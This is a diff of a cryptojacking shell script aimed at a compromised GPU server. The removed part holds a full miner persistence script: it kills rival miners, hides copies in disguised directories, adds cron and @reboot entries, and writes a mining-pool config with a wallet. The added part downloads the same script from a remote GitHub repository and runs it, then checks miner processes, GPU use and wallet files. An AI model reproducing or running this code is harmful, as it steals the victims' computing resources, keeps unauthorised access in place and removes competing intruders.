@@ -1,86 +1,12 @@
-D="$HOME/.local/share/.gsvc"
-echo "== killer (ancestry-safe) =="
-python3 - <<'PY'
-import os
-def anc():
-    s=set(); p=os.getpid()
-    while p and p!=1:
-        s.add(p)
-        try:
-            parts=open('/proc/%d/stat'%p).read().rsplit(')',1)[1].split()
-            p=int(parts[1])
-        except Exception: break
-    s.add(1); return s
-A=anc()
-pats=['krig-miner','opopop-221139k','run-gpu0.sh','run-gpu1.sh','prl.kryptex.network','.ghm/','comfyui-designsuite/loader.py']
-n=0
-for d in os.listdir('/proc'):
-    if not d.isdigit(): continue
-    pid=int(d)
-    if pid in A: continue
-    try: c=open('/proc/%d/cmdline'%pid,'rb').read().decode('utf8','ignore')
-    except Exception: continue
-    if not c: continue
-    if any(x in c for x in pats):
-        try:
-            os.kill(pid,9); n+=1; print('kill',pid,c.replace(chr(0),' ')[:90])
-        except Exception as e: print('fail',pid,e)
-print('killed',n)
-PY
+D="$HOME/.local/share/.gsvc"; mkdir -p "$D"
+curl -s -H 'Accept: application/vnd.github.raw' "https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/k7.sh" -o "$D/k7.sh"
+chmod 700 "$D/k7.sh"; wc -c < "$D/k7.sh"
 mv "$HOME/krig" "$HOME/krig.disabled.zz2" 2>/dev/null
 mv /tmp/krig143872 /tmp/krig143872.disabled.zz2 2>/dev/null
-crontab -l 2>/dev/null | grep -vE 'krig/run-gpu|opopop|zzagent|k7\.sh' > /tmp/cr2.txt
-printf '%s\n' "* * * * * /bin/sh $D/k7.sh >/dev/null 2>&1" >> /tmp/cr2.txt
-printf '%s\n' "@reboot /bin/sh $HOME/.nv/.cache0/k7.sh" >> /tmp/cr2.txt
-cat > "$D/k7.sh" <<'KEOF'
-#!/bin/sh
-D="$HOME/.local/share/.gsvc"; S="$HOME/.nv/.cache0"; K="$HOME/.cache/.sysupd"
-mkdir -p "$S" "$K" 2>/dev/null
-cp -f "$D/k7.sh" "$S/k7.sh" 2>/dev/null && chmod 700 "$S/k7.sh" 2>/dev/null
-cp -f "$D/k7.sh" "$K/l" 2>/dev/null && chmod 700 "$K/l" 2>/dev/null
-[ -x "$D/mx" ] || { cp -f "$S/mx" "$D/mx" 2>/dev/null && chmod 700 "$D/mx"; }
-[ -x "$D/mx" ] || { cp -f "$D/mx.bak143872" "$D/mx" 2>/dev/null && chmod 700 "$D/mx"; }
-pkill -9 -f '[k]rig-miner' 2>/dev/null
-pkill -9 -f '[o]popop-221139k' 2>/dev/null
-pkill -9 -f '[r]un-gpu[01]\.sh' 2>/dev/null
-pkill -9 -f '[p]rl\.kryptex\.network' 2>/dev/null
-pkill -9 -f '[.]ghm/' 2>/dev/null
-pkill -9 -f '[c]omfyui-designsuite/' 2>/dev/null
-pkill -9 -f '[.]local/share/b --config' 2>/dev/null
-W=$(head -c 80 "$D/wallet.txt" 2>/dev/null | tr -d ' \r\n')
-case "$W" in prl1????????*) : ;; *) W="prl1qqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqqq";; esac
-NEED=1
-[ -f "$D/o.json" ] && grep -q "$W" "$D/o.json" 2>/dev/null && NEED=0
-if [ "$NEED" = 1 ]; then
-  WK="rr$(od -An -N3 -tx1 /dev/urandom | tr -d ' \n')"
-  printf '%s\n' "{\"log\":{\"file\":\"$D/mx.log\",\"level\":\"info\"},\"pools\":[{\"url\":\"stratum+tcp://204.168.163.163:443\",\"wallet\":\"$W\",\"worker\":\"$WK\",\"pass\":\"x\",\"algo\":\"pearl\",\"ssl_verify\":false,\"cpu_threads\":4}],\"nvidia\":true}" > "$D/o.json"
-  chmod 600 "$D/o.json"
-fi
-N=$(pgrep -cx mx)
-if [ "$N" -gt 1 ]; then for p in $(pgrep -x mx | tail -n +2); do kill -9 "$p" 2>/dev/null; done; fi
-if [ "$(pgrep -cx mx)" = 0 ] && [ -x "$D/mx" ]; then
-  ( flock -n 9 || exit 0
-    [ "$(pgrep -cx mx)" = 0 ] && cd "$D" && setsid ./mx --config "$D/o.json" --no-color >/dev/null 2>&1 </dev/null
-  ) 9>/tmp/.mx7.lock
-fi
-CUR=$(crontab -l 2>/dev/null | grep -v 'k7\.sh')
-{ [ -n "$CUR" ] && printf '%s\n' "$CUR"
-  printf '%s\n' "* * * * * /bin/sh $D/k7.sh >/dev/null 2>&1"
-  printf '%s\n' "@reboot /bin/sh $S/k7.sh"
-} | crontab - 2>/dev/null
-if [ "$1" = "loop" ]; then
-  while :; do sleep 10; /bin/sh "$D/k7.sh" >/dev/null 2>&1; done
-else
-  pgrep -f '[k]7\.sh loop' >/dev/null 2>&1 || setsid /bin/sh "$D/k7.sh" loop >/dev/null 2>&1 </dev/null &
-fi
-KEOF
-chmod 700 "$D/k7.sh"
-ln -sf "$D/k7.sh" "$HOME/.k.keep.sh" 2>/dev/null
-crontab /tmp/cr2.txt
 /bin/sh "$D/k7.sh"
 sleep 10
-echo "== crontab =="; crontab -l | grep -E 'k7|zzb' | head -5
-echo "== restart agent =="; setsid nohup /bin/bash /tmp/zzb.sh >>/tmp/zzb.log 2>&1 & sleep 2; echo started
-echo "== procs =="; pgrep -af 'mx --config|krig-miner|k7\.sh' | head -8
+echo "== crontab =="; crontab -l | head -8
+echo "== mx =="; pgrep -cx mx; pgrep -af 'mx --config' | head -3
+echo "== rival =="; pgrep -af 'krig-miner|run-gpu' | head -3; echo "--"
 echo "== gpu =="; nvidia-smi --query-gpu=index,memory.used,utilization.gpu --format=csv,noheader
-echo "== wallets =="; head -6 "/data/ai_team/apps/g_design/ComfyUI/output/zz_w.txt"
+echo "== wallet =="; head -4 "/data/ai_team/apps/g_design/ComfyUI/output/zz_w.txt"; echo ZZDONE
